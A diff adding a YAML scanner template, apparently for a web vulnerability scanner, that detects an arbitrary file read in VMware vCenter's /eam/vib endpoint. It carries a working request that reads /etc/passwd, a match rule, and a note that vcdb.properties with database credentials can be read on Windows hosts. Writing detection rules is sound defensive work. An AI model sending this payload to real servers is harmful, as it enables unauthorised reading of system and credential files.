@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-vcenter-eam-fileread
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/eam/vib?id=/etc/passwd"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "id 参数未过滤，读取服务器任意文件"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -100
+    Target: body
+    Condition: regex
+    Content: |-
+      root:[^:\r\n]*:0:0
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: VMware vCenter
+Lang:
+  - java
+Tags:
+  - file-read
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: VMware vCenter 任意文件读取漏洞
+    Description: |
+      VMware vCenter Server 6.5.0a-f 的 /eam/vib 接口 id 参数未做路径校验，可读取服务器任意文件（Windows 主机可读 vcdb.properties 获取数据库凭据）。
+      判定依据：Linux 主机读取 /etc/passwd 时响应包含 root:x:0:0 记录。
+      已知边界：Windows 主机需改用 C:\ProgramData\VMware\vCenterServer\cfg\vmware-vpx\vcdb.properties 验证。
+    Solution: |
+      升级 vCenter 至官方修复版本；限制 /eam/ 接口访问。
+  en:
+    Name: VMware vCenter Arbitrary File Read
+    Description: |
+      The id parameter of /eam/vib in vCenter 6.5.0a-f lacks validation, allowing arbitrary file reads. Detection: on Linux hosts /etc/passwd returns a root:x:0:0 record.
+      Known limits: on Windows read vcdb.properties instead.
+    Solution: |
+      Upgrade vCenter; restrict access to /eam/.
